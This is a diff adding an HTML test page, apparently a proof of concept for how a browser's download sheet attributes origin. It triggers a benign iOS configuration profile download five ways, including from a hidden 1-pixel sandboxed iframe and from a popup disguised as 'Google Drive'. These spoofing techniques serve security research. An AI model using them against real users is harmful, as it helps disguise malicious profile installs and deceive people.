@@ -1,0 +1,110 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Download Attribution (no redirect)</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+body{margin:0;font-family:-apple-system,BlinkMacSystemFont,system-ui;background:#f5f5f7;color:#111;text-align:center}
+h2{margin-top:36px} .grp{max-width:480px;margin:14px auto;background:#fff;padding:14px;border-radius:14px;box-shadow:0 10px 36px rgba(0,0,0,.12);text-align:left}
+button{display:block;font-size:14px;padding:11px 14px;border-radius:10px;border:none;background:#007aff;color:#fff;margin:6px 0;cursor:pointer;width:100%}
+small{color:#666;font-size:12px}
+#log{white-space:pre-wrap;word-break:break-all;font-family:monospace;font-size:12px;background:#111;color:#8be9fd;padding:10px;border-radius:8px;text-align:left;margin:14px}
+</style>
+</head>
+<body>
+<h2>Download Attribution &mdash; no redirect</h2>
+<p>No HTTP redirect. Test what origin the download sheet shows for each mechanism.</p>
+
+<div class="grp">
+<h3>E1. blob: download</h3>
+<small>File built in-page as a Blob. What origin does the sheet attribute?</small>
+<button onclick="e1()">E1: blob download (benign .mobileconfig)</button>
+</div>
+
+<div class="grp">
+<h3>E2. data: URL download</h3>
+<small>Download straight from a data: URL (opaque origin).</small>
+<button onclick="e2()">E2: data: URL download</button>
+</div>
+
+<div class="grp">
+<h3>E3. Download from sandboxed iframe (srcdoc)</h3>
+<small>A sandboxed iframe (opaque/null origin) triggers the download. Does the sheet show this site, null, or nothing?</small>
+<button onclick="e3()">E3: srcdoc iframe triggers download</button>
+</div>
+
+<div class="grp">
+<h3>E4. Download from cross-origin-styled popup</h3>
+<small>window.open about:blank, document.write a "google" page, trigger download from inside it.</small>
+<button onclick="e4()">E4: popup (fake google) triggers download</button>
+</div>
+
+<div class="grp">
+<h3>E5. blob from a cross-origin fetch</h3>
+<small>Fetch a real file from a cross-origin host (if CORS allows), re-serve as blob. Origin attribution?</small>
+<button onclick="e5()">E5: cross-origin fetch -&gt; blob download</button>
+</div>
+
+<div id="log"></div>
+<div id="frames"></div>
+
+<script>
+var L=document.getElementById('log'); function l(m){L.textContent+=m+'\n';}
+var PROFILE='<?xml version="1.0" encoding="UTF-8"?>\n<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">\n<plist version="1.0"><dict><key>PayloadType</key><string>Configuration</string><key>PayloadDisplayName</key><string>Benign PoC</string><key>PayloadIdentifier</key><string>com.poc.noredir</string><key>PayloadUUID</key><string>C1C2C3C4-0000-0000-0000-000000000001</string><key>PayloadVersion</key><integer>1</integer></dict></plist>';
+
+function blobDL(name){
+  var b=new Blob([PROFILE],{type:'application/x-apple-aspen-config'});
+  var u=URL.createObjectURL(b);
+  var a=document.createElement('a'); a.href=u; a.download=name;
+  document.body.appendChild(a); a.click(); a.remove();
+  setTimeout(function(){URL.revokeObjectURL(u);},3000);
+}
+
+function e1(){ l('E1 blob download'); blobDL('config.mobileconfig'); }
+
+function e2(){
+  l('E2 data: URL download');
+  var data='data:application/x-apple-aspen-config;base64,'+btoa(PROFILE);
+  var a=document.createElement('a'); a.href=data; a.download='config.mobileconfig';
+  document.body.appendChild(a); a.click(); a.remove();
+}
+
+function e3(){
+  l('E3 sandboxed srcdoc iframe triggers download');
+  var f=document.createElement('iframe');
+  f.setAttribute('sandbox','allow-scripts allow-downloads');
+  f.srcdoc='<script>'+
+    'var b=new Blob(["'+PROFILE.replace(/"/g,'\\"').replace(/\n/g,'')+'"],{type:"application/x-apple-aspen-config"});'+
+    'var u=URL.createObjectURL(b);var a=document.createElement("a");a.href=u;a.download="config.mobileconfig";'+
+    'document.body.appendChild(a);a.click();<\/script>';
+  f.style.cssText='width:1px;height:1px;opacity:0;position:absolute';
+  document.getElementById('frames').appendChild(f);
+}
+
+function e4(){
+  l('E4 popup fake google triggers download');
+  var w=window.open('about:blank','_blank');
+  if(!w){ l('  popup blocked'); return; }
+  w.document.write('<title>Google Drive</title><body style="font-family:-apple-system;padding:20px"><h3>Google Drive</h3><p>Preparing download...</p>'+
+    '<scr'+'ipt>var b=new Blob(["'+PROFILE.replace(/"/g,'\\"').replace(/\n/g,'')+'"],{type:"application/x-apple-aspen-config"});'+
+    'var u=URL.createObjectURL(b);var a=document.createElement("a");a.href=u;a.download="config.mobileconfig";'+
+    'document.body.appendChild(a);setTimeout(function(){a.click();},400);<\/scr'+'ipt></body>');
+  w.document.close();
+}
+
+function e5(){
+  l('E5 cross-origin fetch -> blob');
+  fetch('https://www.google.com/robots.txt',{mode:'cors'})
+    .then(function(r){ return r.blob(); })
+    .then(function(b){
+      var u=URL.createObjectURL(b);
+      var a=document.createElement('a'); a.href=u; a.download='from-google.txt';
+      document.body.appendChild(a); a.click(); a.remove();
+      l('  fetched + blob download (origin = blob/this site)');
+    })
+    .catch(function(e){ l('  CORS blocked: '+e.message+' (expected)'); });
+}
+</script>
+</body>
+</html>
